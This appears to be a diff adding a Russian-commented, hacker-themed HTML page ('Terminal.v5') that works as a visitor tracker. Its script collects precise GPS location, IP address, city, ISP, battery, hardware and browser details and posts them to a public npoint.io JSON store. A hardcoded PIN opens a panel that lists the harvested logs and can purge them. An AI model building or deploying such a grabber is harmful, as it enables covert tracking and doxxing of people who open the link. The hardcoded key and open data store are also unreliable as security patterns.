@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Protocol v5.0</title>
+    <style>
+        body { font-family: 'Courier New', monospace; background: #000; color: #0f0; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
+        .box { background: #0a0a0a; padding: 25px; border-radius: 5px; width: 90%; max-width: 450px; text-align: center; border: 1px solid #0f0; box-shadow: 0 0 20px #0f0; }
+        h2 { text-transform: uppercase; letter-spacing: 5px; font-size: 1.2rem; margin-bottom: 25px; }
+        button { width: 100%; padding: 15px; margin: 10px 0; border: 1px solid #0f0; background: transparent; color: #0f0; font-weight: bold; cursor: pointer; transition: 0.3s; text-transform: uppercase; }
+        button:hover { background: #0f0; color: #000; }
+        .btn-red { border-color: #f00; color: #f00; display: none; margin-top: 20px; }
+        .btn-red:hover { background: #f00; color: #000; }
+        #status { font-size: 12px; margin: 15px 0; color: #888; }
+        #results { margin-top: 20px; text-align: left; background: #050505; padding: 15px; border: 1px dashed #0f0; display: none; max-height: 400px; overflow-y: auto; font-size: 11px; }
+        .entry { border-bottom: 1px double #222; padding: 10px 0; }
+        .highlight { color: #fff; font-weight: bold; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>Terminal.v5</h2>
+    <button onclick="ultimateScan()">EXTRACT ALL DATA</button>
+    <button onclick="accessPanel()">ADMIN LOGIN</button>
+    <div id="status">STATUS: STANDBY</div>
+    <div id="results"></div>
+    <button class="btn-red" id="clearBtn" onclick="wipe()">PURGE DATABASE</button>
+</div>
+
+<script>
+    // Твой новый актуальный адрес API
+    const API_URL = "https://api.npoint.io/6e6da71fc2c5d6304e2d";
+
+    function getHardwareInfo() {
+        const canvas = document.createElement('canvas');
+        const gl = canvas.getContext('webgl');
+        const debugInfo = gl ? gl.getExtension('WEBGL_debug_renderer_info') : null;
+        return {
+            gpu: debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : "Hidden",
+            cores: navigator.hardwareConcurrency || "N/A",
+            mem: navigator.deviceMemory || "N/A",
+            plat: navigator.platform,
+            touch: navigator.maxTouchPoints,
+            ratio: window.devicePixelRatio,
+            res: `${window.screen.width}x${window.screen.height}`
+        };
+    }
+
+    async function ultimateScan() {
+        const st = document.getElementById('status');
+        st.innerText = "STATUS: EXTRACTION_IN_PROGRESS...";
+        
+        let report = {
+            id: Math.floor(Math.random() * 10000),
+            time: new Date().toLocaleString("ru-RU"),
+            geo: "ACCESS_DENIED",
+            ip_data: {},
+            battery: "N/A",
+            hw: getHardwareInfo(),
+            software: {
+                ua: navigator.userAgent,
+                lang: navigator.language,
+                tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                cookies: navigator.cookieEnabled ? "YES" : "NO",
+                online: navigator.onLine ? "YES" : "NO"
+            }
+        };
+
+        // GPS
+        const pos = () => new Promise(res => {
+            navigator.geolocation.getCurrentPosition(
+                p => res(`${p.coords.latitude}, ${p.coords.longitude}`),
+                () => res("USER_BLOCKED_GPS"),
+                { enableHighAccuracy: true, timeout: 5000 }
+            );
+        });
+        report.geo = await pos();
+
+        // Battery
+        if (navigator.getBattery) {
+            const b = await navigator.getBattery();
+            report.battery = `${Math.round(b.level * 100)}% (${b.charging ? 'Charging' : 'Discharging'})`;
+        }
+
+        // IP & Network
+        try {
+            const res = await fetch('https://ipapi.co/json/');
+            const d = await res.json();
+            report.ip_data = { ip: d.ip, city: d.city, isp: d.org, country: d.country_name };
+        } catch(e) { report.ip_data = "NETWORK_ERROR"; }
+
+        // Save
+        try {
+            const get = await fetch(API_URL);
+            let db = await get.json();
+            if (!Array.isArray(db)) db = [];
+            db.push(report);
+            await fetch(API_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(db)
+            });
+            st.innerText = "STATUS: DATA_SAVED";
+            alert("Все доступные системные данные извлечены и сохранены.");
+        } catch(e) { 
+            st.innerText = "STATUS: ERROR"; 
+            console.error(e);
+        }
+    }
+
+    async function accessPanel() {
+        const key = prompt("ENTER SYSTEM KEY:"); 
+        if (key !== "3664") return alert("WRONG KEY");
+
+        document.getElementById('clearBtn').style.display = 'block';
+        const resDiv = document.getElementById('results');
+        resDiv.style.display = 'block';
+        resDiv.innerHTML = "LOADING_LOGS...";
+
+        try {
+            const res = await fetch(API_URL);
+            const logs = await res.json();
+            
+            if (!logs || logs.length === 0) {
+                resDiv.innerHTML = "DATABASE IS EMPTY";
+                return;
+            }
+
+            resDiv.innerHTML = logs.reverse().map(l => `
+                <div class="entry">
+                    <span class="highlight">LOG_${l.id} [${l.time}]</span><br>
+                    📍 GPS: ${l.geo}<br>
+                    🌐 IP: ${l.ip_data ? l.ip_data.ip : 'N/A'} (${l.ip_data ? l.ip_data.city : 'N/A'}, ${l.ip_data ? l.ip_data.country : 'N/A'})<br>
+                    🏢 ISP: ${l.ip_data ? l.ip_data.isp : 'N/A'}<br>
+                    🔋 BAT: ${l.battery}<br>
+                    🎮 GPU: ${l.hw.gpu}<br>
+                    🧠 CPU: ${l.hw.cores} Cores / RAM: ${l.hw.mem}GB<br>
+                    📱 DEVICE: ${l.hw.res} / ${l.hw.plat}<br>
+                    🌍 TZ: ${l.software.tz}<br>
+                    <details><summary>[USER_AGENT]</summary>${l.software.ua}</details>
+                </div>
+            `).join('');
+        } catch(e) { 
+            resDiv.innerHTML = "READ_ERROR: Check if database is initialized with []"; 
+            console.error(e);
+        }
+    }
+
+    async function wipe() {
+        if (!confirm("PURGE ALL DATA?")) return;
+        try {
+            await fetch(API_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify([])
+            });
+            location.reload();
+        } catch(e) {
+            alert("Error during wipe");
+        }
+    }
+</script>
+
+</body>
+</html>
